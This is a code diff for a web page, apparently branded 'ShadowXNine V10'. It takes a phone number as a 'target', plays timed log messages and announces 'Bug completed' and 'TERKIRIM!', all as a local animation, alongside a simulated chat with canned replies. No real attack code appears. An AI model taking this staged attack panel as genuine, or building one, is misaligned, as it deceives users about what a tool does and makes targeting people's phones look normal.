+  var total = 0;
+
+  function log(msg,type){
+    var logs = $("#logs");
+    var line = document.createElement("div");
+    line.className = "log " + (type||"");
+    line.textContent = "[CORE] " + msg;
+    logs.appendChild(line);
+    logs.scrollTop = logs.scrollHeight;
+  }
+  function wait(ms){return new Promise(function(r){setTimeout(r,ms)})}
+
+  window.startSimulation = async function(){
+    if(running) return;
+    var target = $("#target").value.trim();
+    if(!/^[0-9]{8,15}$/.test(target)){
+      toast("MASUKKAN NOMOR VALID","warn");
+      return;
+    }
+    running = true;
+    var btn = $("#runButton");
+    var progress = $("#progress");
+    var result = $("#result");
+    btn.disabled = true;
+    result.classList.add("hidden");
+    result.innerHTML = "";
+    progress.style.width = "0%";
+    $("#logs").innerHTML = "";
+
+    var steps = [
+      "Loading ShadowXNine modules...",
+      "Initializing visual engine...",
+      "Preparing local target preview...",
+      "Running " + selectedMode + " animation...",
+      "Processing interface transitions...",
+      "Finalizing local session..."
+    ];
+    log("New session created.","good");
+    log("Demo target: " + target);
+    log("Selected mode: " + selectedMode,"warn");
+
+    for(var i=0;i<steps.length;i++){
+      await wait(selectedMode==="DELAY SYSTEM"?1000:600);
+      log(steps[i]);
+      progress.style.width = Math.round((i+1)/steps.length*100) + "%";
+    }
+    await wait(400);
+    log("Bug completed.","good");
+
+    result.classList.remove("hidden");
+    result.innerHTML =
+      '<div class="result">'+
+        '<div class="success-icon">✓</div>'+
+        '<h2 style="color:var(--green)">SUCCESS</h2>'+
+        '<p>Bug completed successfully.</p>'+
+        '<p>MODE: '+esc(selectedMode)+'</p>'+
+        '<p style="color:var(--amber);margin-top:15px;letter-spacing:3px">TERKIRIM!</p>'+
+      '</div>';
+
+    total++;
+    $("#total").textContent = String(total).padStart(2,"0");
+    addHistory(target,selectedMode);
+
+    running = false;
+    btn.disabled = false;
+  };
+
+  function addHistory(target,mode){
+    var history = $("#history");
+    if(history.textContent.indexOf("NO SESSION HISTORY") !== -1) history.innerHTML = "";
+    var item = document.createElement("div");
+    item.className = "history-item";
+    item.innerHTML = '<span>'+esc(mode)+' / '+esc(target)+'</span><small>SUCCESS</small>';
+    history.prepend(item);
+  }
+
+  /* =========================================================
+     CHAT
+     ========================================================= */
+  var USERS = [
+    {n:"Riko", c:"#7c3aed"},
+    {n:"Zea", c:"#be185d"},
+    {n:"Bagas", c:"#0e7490"},
+    {n:"Nanda", c:"#b45309"},
+    {n:"VillainUser_01", c:"#a855f7"}
+  ];
+  function initials(name){
+    return name.replace(/[^A-Za-z ]/g,"").split(" ").filter(Boolean).map(function(w){return w[0]}).slice(0,2).join("").toUpperCase() || "S9";
+  }
+  function userColor(name){
+    var u = USERS.filter(function(x){return x.n===name})[0];
+    return u ? u.c : "#6d28d9";
+  }
+
+  var state = {
+    active:"global",
+    rooms:[
+      {id:"global", name:"GLOBAL CHAT", type:"GLOBAL", online:128, unread:0,
+        msgs:[
+          {id:uid(),k:"sys",text:"Ruang publik · simulasi lokal. Pesan tidak dikirim ke server mana pun."},
+          {id:uid(),k:"them",from:"Riko",text:"ada yang udah coba preset FPS booster V10?",time:"21:04"},
+          {id:uid(),k:"me",text:"udah, aman buat HP 4GB. ini demo lokal ya bro",time:"21:05"},
+          {id:uid(),k:"them",from:"Zea",text:"grafiknya jadi lebih enteng sih 🔥",time:"21:06"}
+        ]},
+      {id:"private", name:"PRIVATE · RIKO", type:"PRIVATE", online:1, unread:0,
+        msgs:[
+          {id:uid(),k:"sys",text:"Private chat simulasi dengan Riko."},
+          {id:uid(),k:"them",from:"Riko",text:"bro, menu aim assist demo nya kepake?",time:"20:41"},
+          {id:uid(),k:"me",text:"cuma buat lihat tampilan, bukan cheat beneran",time:"20:42"},
+          {id:uid(),k:"them",from:"Riko",text:"sip, aman 👍",time:"20:42"}
+        ]},
+      {id:"group", name:"SQUAD VILLAIN", type:"GROUP", online:6, unread:0,
+        msgs:[
+          {id:uid(),k:"sys",text:"Kamu bergabung ke grup Squad Villain (simulasi)."},
+          {id:uid(),k:"them",from:"Bagas",text:"malam ini mabar jam 9 ya",time:"19:58"},
+          {id:uid(),k:"me",text:"gas 🚀",time:"19:59"},
+          {id:uid(),k:"them",from:"Nanda",text:"aku telat dikit, jemput dulu",time:"20:02"}
+        ]}
+    ]
+  };
+
+  var EMOJIS = ["🔥","😂","💀","😎","👑","🎯","⚡","💜","👍","😅","🙏","🚀","🥶","😈","🫡","✨","💥","🤝","😭","🖤","👀","🎮","🛡️","💬"];
+
+  function roomById(id){return state.rooms.filter(function(r){return r.id===id})[0] || state.rooms[0]}
+  function totalUnread(){return state.rooms.reduce(function(a,r){return a+(r.unread||0)},0)}
+
+  function msgHTML(m){
+    if(m.k==="sys") return '<div class="sys-msg">'+esc(m.text)+'</div>';
+    var me = m.k==="me";
+    var name = me ? "Kamu" : (m.from || "User");
+    return '<div class="msg '+(me?"me":"them")+'" data-id="'+m.id+'">'+
+      (me?"":'<span class="m-av">'+esc(initials(name))+'</span>')+
+      '<div class="bubble-wrap">'+
+        (me?"":'<div class="who">'+esc(name)+'</div>')+
+        '<div class="bubble">'+esc(m.text)+'</div>'+
+        '<div class="meta"><span>'+esc(m.time||"")+'</span>'+(me?'<span class="tick">✓✓</span>':"")+'</div>'+
+        (me?'<div class="msg-actions"><button data-act="copy">SALIN</button><button class="del" data-act="del">HAPUS</button></div>':"")+
+      '</div></div>';
+  }
+
+  function renderChat(){
+    var room = roomById(state.active);
+    var body = $("#chatBody");
+    body.innerHTML = '<div class="dayline">HARI INI · '+esc(room.type)+'</div>' + room.msgs.map(msgHTML).join("");
+    body.scrollTop = body.scrollHeight;
+
+    var fb = $("#fcBody");
+    fb.innerHTML = body.innerHTML;
+    fb.scrollTop = fb.scrollHeight;
+
+    $("#fcName").textContent = room.name;
+    $("#fcSub").textContent = room.online + " online · simulasi lokal";
+    $("#onlineCount").textContent = room.online;
+
+    var chips = state.rooms.map(function(r){
+      return '<button class="room-chip'+(r.id===state.active?" active":"")+'" data-room="'+r.id+'">'+
+        esc(r.name) + (r.unread?'<span class="cnt">'+r.unread+'</span>':"") + '</button>';
+    }).join("");
+    chips += '<button class="room-chip add" data-newroom="1">+ ROOM</button>';
+    $("#roomChips").innerHTML = chips;
+
+    var strip = '<span class="online-label">ONLINE ▸</span>';
+    USERS.forEach(function(u){
+      strip += '<span class="online-chip'+(u.n==="VillainUser_01"?" me":"")+'" data-user="'+esc(u.n)+'">'+
+        '<span class="mini">'+esc(initials(u.n))+'</span>'+esc(u.n)+'</span>';
+    });
+    $("#onlineStrip").innerHTML = strip;
+
+    updateBadges();
+  }
+
+  function updateBadges(){
+    var n = totalUnread();
+    $("#fabBadge").textContent = n;
+    $("#fabBadge").classList.toggle("show",n>0);
+    $("#roomBadge").textContent = n;
+    $("#roomBadge").classList.toggle("show",n>0);
+  }
+  function clearUnread(){
+    state.rooms.forEach(function(r){r.unread=0});
+    updateBadges();
+  }
+
+  function sendMessage(text){
+    text = text.trim();
+    if(!text) return;
+    var room = roomById(state.active);
+    room.msgs.push({id:uid(),k:"me",text:text,time:nowTime()});
+    renderChat();
+    fakeReply(room);
+  }
+
+  var replyBank = [
+    "wih mantap 🔥","siap, aku catat","itu masih simulasi ya, bukan cheat asli",
+    "gas lanjut","tampilan V10 ini enak dipake 😎","oke, nanti aku cek",
+    "mabar nanti malam?","noted 👍","keren juga dark purple nya",
+    "ngomong dulu, HP low end aman ga?"
+  ];
+
+  function fakeReply(room){
+    var names = room.type==="PRIVATE" ? ["Riko"] : ["Riko","Zea","Bagas","Nanda"];
+    var who = names[Math.floor(Math.random()*names.length)];
+    var typing = $("#typing");
+    if(!$("#tab-chat").classList.contains("hidden") && !$("#floatChat").classList.contains("open")){
+      $("#typingName").textContent = who + " sedang mengetik";
+      typing.classList.add("show");
+    }
+    setTimeout(function(){
+      typing.classList.remove("show");
+      room.msgs.push({
+        id:uid(),k:"them",from:who,
+        text:replyBank[Math.floor(Math.random()*replyBank.length)],
+        time:nowTime()
+      });
+      if(!$("#tab-chat").classList.contains("hidden")){
+        renderChat();
+      } else {
+        room.unread = (room.unread||0) + 1;
+        if($("#floatChat").classList.contains("open")) renderChat();
+        updateBadges();
+      }
+    },1100 + Math.random()*900);
+  }
+
+  $("#chatForm").addEventListener("submit",function(e){
+    e.preventDefault();
+    var inp = $("#chatInput");
+    sendMessage(inp.value);
+    inp.value = "";
+  });
+
+  $("#roomChips").addEventListener("click",function(e){
+    var chip = e.target.closest("[data-room]");
+    if(chip){
+      state.active = chip.getAttribute("data-room");
+      roomById(state.active).unread = 0;
+      renderChat();
+      return;
+    }
+    if(e.target.closest("[data-newroom]")) openNewRoomSheet();
+  });
+
+  function openNewRoomSheet(){
+    openSheet(
+      '<h3><span class="s-ico">+</span>CREATE ROOM</h3>'+
+      '<p style="color:var(--muted);font-family:\'Share Tech Mono\',monospace;font-size:11px;line-height:1.7">Buat ruang chat baru (tersimpan di sesi simulasi ini saja).</p>'+
+      '<label class="label" for="newRoomName">NAMA ROOM</label>'+
+      '<input class="field" id="newRoomName" maxlength="22" placeholder="Contoh: Squad Malam">'+
+      '<label class="label">TIPE ROOM</label>'+
+      '<div class="seg" id="newRoomType">'+
+        '<button type="button" class="on" data-type="GLOBAL">GLOBAL</button>'+
+        '<button type="button" data-type="PRIVATE">PRIVATE</button>'+
+        '<button type="button" data-type="GROUP">GROUP</button>'+
+      '</div>'+
+      '<button class="btn2" id="doCreateRoom" style="border-color:var(--red);color:var(--red2)">BUAT ROOM</button>'
+    );
+    var type = "GLOBAL";
+    $("#newRoomType").addEventListener("click",function(e){
+      var b = e.target.closest("[data-type]");
+      if(!b) return;
+      type = b.getAttribute("data-type");
+      $$("#newRoomType button").forEach(function(x){x.classList.toggle("on",x===b)});
+    });
+    $("#doCreateRoom").addEventListener("click",function(){
+      var name = ($("#newRoomName").value||"").trim();
+      if(!name){toast("NAMA ROOM KOSONG","warn");return}
+      var id = "r"+Math.random().toString(36).slice(2,6);
+      state.rooms.push({
+        id:id,name:name.toUpperCase(),type:type,
+        online:type==="GROUP"?4:1,unread:0,
+        msgs:[{id:uid(),k:"sys",text:"Room "+name+" dibuat (simulasi lokal)."}]
+      });
+      state.active = id;
+      closeSheet();
+      renderChat();
+      toast("ROOM DIBUAT","ok");
+    });
+  }
+
+  $("#btnEmoji").addEventListener("click",function(){
+    $("#emojiPanel").classList.toggle("show");
+  });
+  $("#emojiPanel").innerHTML = EMOJIS.map(function(em){
+    return '<button type="button" data-em="'+em+'">'+em+'</button>';
+  }).join("");
+  $("#emojiPanel").addEventListener("click",function(e){
+    var b = e.target.closest("[data-em]");
+    if(!b) return;
+    var inp = $("#chatInput");
+    inp.value += b.getAttribute("data-em");
+    inp.focus();
+  });
+
+  function bindMsgActions(container){
+    container.addEventListener("click",function(e){
+      var act = e.target.closest("[data-act]");
+      if(act){
+        e.stopPropagation();
+        var msgEl = act.closest(".msg");
+        var id = msgEl.getAttribute("data-id");
+        var room = roomById(state.active);
+        if(act.getAttribute("data-act")==="del"){
+          room.msgs = room.msgs.filter(function(m){return m.id!==id});
+          renderChat();
+          toast("PESAN DIHAPUS","warn");
+        } else {
+          var m = room.msgs.filter(function(x){return x.id===id})[0];
+          if(m && navigator.clipboard){
+            navigator.clipboard.writeText(m.text)
+              .then(function(){toast("PESAN DISALIN","ok")})
+              .catch(function(){toast("GAGAL MENYALIN","warn")});
+          } else if(m){
+            toast("PESAN: "+m.text);
+          }
+        }
+        return;
+      }
+      var bubble = e.target.closest(".msg.me");
+      if(bubble){
+        var isSel = bubble.classList.contains("sel");
+        $$(".msg.sel",container).forEach(function(x){x.classList.remove("sel")});
+        if(!isSel) bubble.classList.add("sel");
+      }
+    });
+  }
+  bindMsgActions($("#chatBody"));
+  bindMsgActions($("#fcBody"));
+
+  $("#btnProfile").addEventListener("click",function(){
+    var room = roomById(state.active);
+    var users = USERS.map(function(u){
+      return '<div class="list-item">'+
+        '<span class="mini">'+esc(initials(u.n))+'</span>'+
+        '<div class="lt"><strong>'+esc(u.n)+'</strong><span>'+(u.n==="VillainUser_01"?"Kamu · online":"online · simulasi")+'</span></div>'+
+        (u.n==="VillainUser_01"?'<span class="tag">YOU</span>':"")+
+        '</div>';
+    }).join("");
+    openSheet(
+      '<h3><span class="s-ico">◉</span>USER PROFILE</h3>'+
+      '<div class="list-item"><span class="mini" style="width:42px;height:42px;font-size:14px">S9</span>'+
+      '<div class="lt"><strong>VILLAINUSER_01</strong><span>MEMBER PREMIUM · SINCE 2025</span></div><span class="tag">ONLINE</span></div>'+
+      '<div class="stats" style="grid-template-columns:repeat(3,1fr)">'+
+        '<div class="stat"><small>PESAN</small><h2>128</h2></div>'+
+        '<div class="stat"><small>ROOM</small><h2>3</h2></div>'+
+        '<div class="stat"><small>VERSI</small><h2>V10</h2></div>'+
+      '</div>'+
+      '<label class="label">ONLINE USERS · '+room.online+'</label>'+
+      '<div class="list">'+users+'</div>'+
+      '<button class="btn2" data-close style="margin-top:14px">TUTUP</button>'
+    );
+  });
+
+  $("#btnRooms").addEventListener("click",function(){
+    var list = state.rooms.map(function(r){
+      return '<div class="list-item">'+
+        '<span class="mini" style="background:#0c0c11;color:var(--red2);border:1px solid var(--red)">▣</span>'+
+        '<div class="lt"><strong>'+esc(r.name)+'</strong><span>'+r.type+' · '+r.online+' ONLINE</span></div>'+
+        (r.unread?'<span class="tag">'+r.unread+'</span>':"")+
+        '</div>';
+    }).join("");
+    openSheet(
+      '<h3><span class="s-ico">▣</span>DAFTAR ROOM</h3>'+
+      '<p style="color:var(--muted);font-family:\'Share Tech Mono\',monospace;font-size:11px;line-height:1.7">Global, private, dan group chat — semua simulasi lokal.</p>'+
+      '<div class="list">'+list+'</div>'+
+      '<button class="btn2" id="sheetNewRoom" style="border-color:var(--red);color:var(--red2)">+ CREATE ROOM</button>'+
+      '<button class="btn2" data-close>TUTUP</button>'
+    );
+    $("#sheetNewRoom").addEventListener("click",openNewRoomSheet);
+  });
+
+  $("#onlineStrip").addEventListener("click",function(e){
+    var chip = e.target.closest("[data-user]");
+    if(!chip) return;
+    var n = chip.getAttribute("data-user");
+    openSheet(
+      '<h3><span class="s-ico">◉</span>'+esc(n)+'</h3>'+
+      '<div class="list-item"><span class="mini">'+esc(initials(n))+'</span>'+
+      '<div class="lt"><strong>'+esc(n)+'</strong><span>online · profil simulasi</span></div><span class="tag">ONLINE</span></div>'+
+      '<button class="btn2" id="dmUser" style="border-color:var(--red);color:var(--red2)">KIRIM PESAN PRIVATE</button>'+
+      '<button class="btn2" data-close>TUTUP</button>'
+    );
+    $("#dmUser").addEventListener("click",function(){
+      var id = "p"+n.toLowerCase();
+      var existing = state.rooms.filter(function(r){return r.id===id})[0];
+      if(!existing){
+        state.rooms.push({
+          id:id,name:"PRIVATE · "+n.toUpperCase(),type:"PRIVATE",online:1,unread:0,
+          msgs:[{id:uid(),k:"sys",text:"Private chat simulasi dengan "+n+"."}]
+        });
+      }
+      state.active = id;
+      closeSheet();
+      goTab("chat");
+      toast("PRIVATE CHAT DIBUKA","ok");
+    });
+  });
+
+  var incomingBank = [
+    {from:"Zea",text:"ada update V10 nih, cek dashboard 🔥"},
+    {from:"Bagas",text:"room group udah ada yang masuk?"},
+    {from:"Nanda",text:"preset grafis paling ringan yang mana?"},
+    {from:"Riko",text:"chat ini simulasi lokal kan? biar ga bingung"}
+  ];
+  setInterval(function(){
+    if(document.hidden) return;
+    var room = state.rooms[0];
+    var pick = incomingBank[Math.floor(Math.random()*incomingBank.length)];
+    room.msgs.push({id:uid(),k:"them",from:pick.from,text:pick.text,time:nowTime()});
+    if(room.msgs.length>40) room.msgs.splice(1,room.msgs.length-40);
+    var visible = !$("#tab-chat").classList.contains("hidden") || $("#floatChat").classList.contains("open");
+    if(visible){renderChat()} else {room.unread = (room.unread||0)+1; updateBadges()}
+  },16000);
+
+  /* =========================================================
+     FLOATING CHAT
+     ========================================================= */
+  var fab = $("#fab");
+  var floatChat = $("#floatChat");
+  var dragInfo = {active:false, moved:false, x:0, y:0, startX:0, startY:0, target:null};
+
+  function openFloat(){
+    floatChat.classList.add("open");
+    floatChat.classList.remove("mini");
+    renderChat();
+    positionFloatNearFab();
+  }
+  function closeFloat(){
+    floatChat.classList.remove("open");
+    floatChat.style.left = "";
+    floatChat.style.top = "";
+    floatChat.style.right = "";
+    floatChat.style.bottom = "";
+    $("#fcEmoji").classList.remove("show");
+  }
+  function positionFloatNearFab(){
+    if(floatChat.style.left) return;
+    var r = fab.getBoundingClientRect();
+    var vw = window.innerWidth;
+    var vh = window.innerHeight;
+    var w = floatChat.offsetWidth || 330;
+    var h = floatChat.offsetHeight || 430;
+    var left = Math.min(Math.max(12, r.right - w), vw - w - 12);
+    var top = Math.min(Math.max(12, r.top - h - 10), vh - h - 12);
+    floatChat.style.left = left + "px";
+    floatChat.style.top = top + "px";
+    floatChat.style.right = "auto";
+    floatChat.style.bottom = "auto";
+  }
+
+  fab.addEventListener("pointerdown",function(e){
+    dragInfo.active = true;
+    dragInfo.moved = false;
+    dragInfo.target = fab;
+    dragInfo.startX = e.clientX;
+    dragInfo.startY = e.clientY;
+    var r = fab.getBoundingClientRect();
+    dragInfo.x = e.clientX - r.left;
+    dragInfo.y = e.clientY - r.top;
+    fab.setPointerCapture(e.pointerId);
+  });
+
+  $("#fcTop").addEventListener("pointerdown",function(e){
+    if(e.target.closest("button")) return;
+    dragInfo.active = true;
+    dragInfo.moved = false;
+    dragInfo.target = floatChat;
+    dragInfo.startX = e.clientX;
+    dragInfo.startY = e.clientY;
+    var r = floatChat.getBoundingClientRect();
+    dragInfo.x = e.clientX - r.left;
+    dragInfo.y = e.clientY - r.top;
+    floatChat.style.left = r.left + "px";
+    floatChat.style.top = r.top + "px";
+    floatChat.style.right = "auto";
+    floatChat.style.bottom = "auto";
+    $("#fcTop").setPointerCapture(e.pointerId);
+  });
+
+  document.addEventListener("pointermove",function(e){
+    if(!dragInfo.active || !dragInfo.target) return;
+    if(Math.abs(e.clientX-dragInfo.startX)>5 || Math.abs(e.clientY-dragInfo.startY)>5) dragInfo.moved = true;
+    if(!dragInfo.moved) return;
+    var el = dragInfo.target;
+    var w = el.offsetWidth, h = el.offsetHeight;
+    var left = Math.min(Math.max(8, e.clientX - dragInfo.x), window.innerWidth - w - 8);
+    var top = Math.min(Math.max(8, e.clientY - dragInfo.y), window.innerHeight - h - 8);
+    el.style.left = left + "px";
+    el.style.top = top + "px";
+    el.style.right = "auto";
+    el.style.bottom = "auto";
+  });
+
+  document.addEventListener("pointerup",function(){
+    if(!dragInfo.active) return;
+    var wasFab = dragInfo.target === fab;
+    var moved = dragInfo.moved;
+    dragInfo.active = false;
+    dragInfo.target = null;
+    if(wasFab && !moved){
+      if(floatChat.classList.contains("open")) closeFloat();
+      else openFloat();
+    }
+  });
+
+  $("#fcClose").addEventListener("click",closeFloat);
+  $("#fcMin").addEventListener("click",function(){
+    floatChat.classList.toggle("mini");
+    if(!floatChat.classList.contains("mini")){
+      var b = $("#fcBody"); b.scrollTop = b.scrollHeight;
+    }
+  });
+  $("#fcEmojiBtn").addEventListener("click",function(){
+    $("#fcEmoji").classList.toggle("show");
+  });
+  $("#fcEmoji").innerHTML = EMOJIS.slice(0,16).map(function(em){
+    return '<button type="button" data-fem="'+em+'">'+em+'</button>';
+  }).join("");
+  $("#fcEmoji").addEventListener("click",function(e){
+    var b = e.target.closest("[data-fem]");
+    if(!b) return;
+    var inp = $("#fcInput");
+    inp.value += b.getAttribute("data-fem");
+    inp.focus();
+  });
+  $("#fcForm").addEventListener("submit",function(e){
+    e.preventDefault();
+    var inp = $("#fcInput");
+    sendMessage(inp.value);
+    inp.value = "";
+  });
+
+  /* =========================================================
+     INIT
+     ========================================================= */
+  renderChat();
+  updateBadges();
+  $("#onlineCount").textContent = roomById("global").online;
+  $("#total").textContent = "00";
+
+  window.addEventListener("resize",function(){
+    if(!floatChat.classList.contains("open")) return;
+    var r = floatChat.getBoundingClientRect();
+    if(r.right > window.innerWidth || r.bottom > window.innerHeight){
+      floatChat.style.left = "";
+      floatChat.style.top = "";
+      positionFloatNearFab();
+    }
+  });
+
+  window.addEventListener("keydown",function(e){
+    if(e.key==="Escape" && floatChat.classList.contains("open")) closeFloat();
+  });
 })();
 </script>
 </body>
